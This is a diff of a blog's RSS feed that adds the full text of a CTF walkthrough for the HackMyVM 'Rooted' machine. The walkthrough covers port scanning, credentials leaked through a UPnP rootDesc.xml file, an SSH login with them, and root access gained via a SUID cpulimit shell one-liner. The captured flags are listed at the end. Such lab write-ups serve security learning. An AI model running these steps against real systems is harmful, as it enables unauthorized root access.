@@ -1,63 +1,127 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Cpulimit on Null Blog</title>
     <link>https://nvru.github.io/tags/cpulimit/</link>
     <description>Recent content in Cpulimit on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Wed, 12 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/cpulimit/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Wed, 12 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/cpulimit/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Rooted - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/rooted/</link>
       <pubDate>Wed, 12 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/rooted/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.6&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access using credentials disclosed by the UPnP service, and escalate privileges by abusing a SUID &lt;code&gt;cpulimit&lt;/code&gt; binary.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/rooted/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.6 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8888/tcp open  upnp    syn-ack MiniUPnP 2.3.9 (UPnP 1.1)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| fingerprint-strings:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   FourOhFourRequest, GetRequest:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     HTTP/1.0 404 Not Found
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 134
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   GenericLines:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   HTTPOptions:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     HTTP/1.0 501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   RTSPRequest:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     RTSP/1.0 501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Rooted machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.6</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access using credentials disclosed by the UPnP service, and escalate privileges by abusing a SUID <code>cpulimit</code> binary.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hmv/rooted/vm.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.6 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>8888/tcp open  upnp    syn-ack MiniUPnP 2.3.9 (UPnP 1.1)
+</span></span><span style="display:flex;"><span>| fingerprint-strings:
+</span></span><span style="display:flex;"><span>|   FourOhFourRequest, GetRequest:
+</span></span><span style="display:flex;"><span>|     HTTP/1.0 404 Not Found
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 134
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   GenericLines:
+</span></span><span style="display:flex;"><span>|     501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   HTTPOptions:
+</span></span><span style="display:flex;"><span>|     HTTP/1.0 501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   RTSPRequest:
+</span></span><span style="display:flex;"><span>|     RTSP/1.0 501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span></code></pre></div><p>The scan revealed two exposed services:</p>
+<ul>
+<li>SSH on port <code>22</code></li>
+<li>UPnP on port <code>8888</code></li>
+</ul>
+<p>Since the UPnP service was less common, I started by enumerating it.</p>
+<hr>
+<h3 id="upnp-enumeration">UPnP Enumeration</h3>
+<p>After some research, I found that the MiniUPnP service exposes a <code>rootDesc.xml</code> file.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://www.rapid7.com/blog/post/2020/12/22/upnp-with-a-holiday-cheer/">https://www.rapid7.com/blog/post/2020/12/22/upnp-with-a-holiday-cheer/</a></li>
+</ul>
+<p>I retrieved the XML file with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.10.10.6:8888/rootDesc.xml
+</span></span></code></pre></div><p>The response contained what appeared to be valid credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upnp:nat123!
+</span></span></code></pre></div><p><img alt="UPnP Credentials" loading="lazy" src="/images/hmv/rooted/upnp_creds.png"></p>
+<p>Since SSH was exposed on port <code>22</code>, I tested these credentials against the SSH service.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>The credentials were valid for the <code>upnp</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: upnp
+</span></span><span style="display:flex;"><span>Password: nat123!
+</span></span></code></pre></div><p>I connected to the machine using SSH:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh upnp@10.10.10.6
+</span></span></code></pre></div><p><img alt="SSH Login" loading="lazy" src="/images/hmv/rooted/ssh_upnp.png"></p>
+<p>After obtaining a shell, I first checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The <code>upnp</code> user did not have any useful sudo permissions.</p>
+<p><img alt="No Sudo Permissions" loading="lazy" src="/images/hmv/rooted/no_sudo.png"></p>
+<p>Since sudo was not an option, I continued looking for other privilege-escalation opportunities.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="suid-enumeration">SUID Enumeration</h3>
+<p>I searched the filesystem for SUID binaries:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>A <code>cpulimit</code> binary with the SUID bit set was found.</p>
+<p><img alt="SUID Files" loading="lazy" src="/images/hmv/rooted/find_suid.png"></p>
+<p>A SUID binary runs with the privileges of its owner. Since <code>cpulimit</code> was running with elevated privileges, I investigated whether it could be abused to execute another program with those privileges.</p>
+<hr>
+<h3 id="cpulimit">cpulimit</h3>
+<p>I checked the available options:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cpulimit --help
+</span></span></code></pre></div><p><img alt="cpulimit Help" loading="lazy" src="/images/hmv/rooted/cpulimit_help.png"></p>
+<p>The <code>-f</code> option allows the specified program to run in the foreground, while <code>-l</code> specifies the CPU usage limit.</p>
+<p>A CPU limit needs to be supplied. Without one, attempting to launch a shell can cause the process to exit immediately.</p>
+<p>GTFOBins documents a similar technique:</p>
+<ul>
+<li><a href="https://gtfobins.org/gtfobins/cpulimit/">https://gtfobins.org/gtfobins/cpulimit/</a></li>
+</ul>
+<p>I used:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cpulimit -l <span style="color:#ae81ff">100</span> -f -- /bin/sh -p
+</span></span></code></pre></div><p>The command spawned a privileged shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/rooted/root.png"></p>
+<p>I verified the privileges:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>The shell was running as <code>root</code>, completing the privilege escalation.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>upnp:nat123!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:70f631df929ad442dee6a7b461e3b628ad7856c6c56c63b416c4396c93ac6c96
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:37149263831ce0ea0278305dcb04b680e7b0fcff6133cf2ec8af49b235ea41ba
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
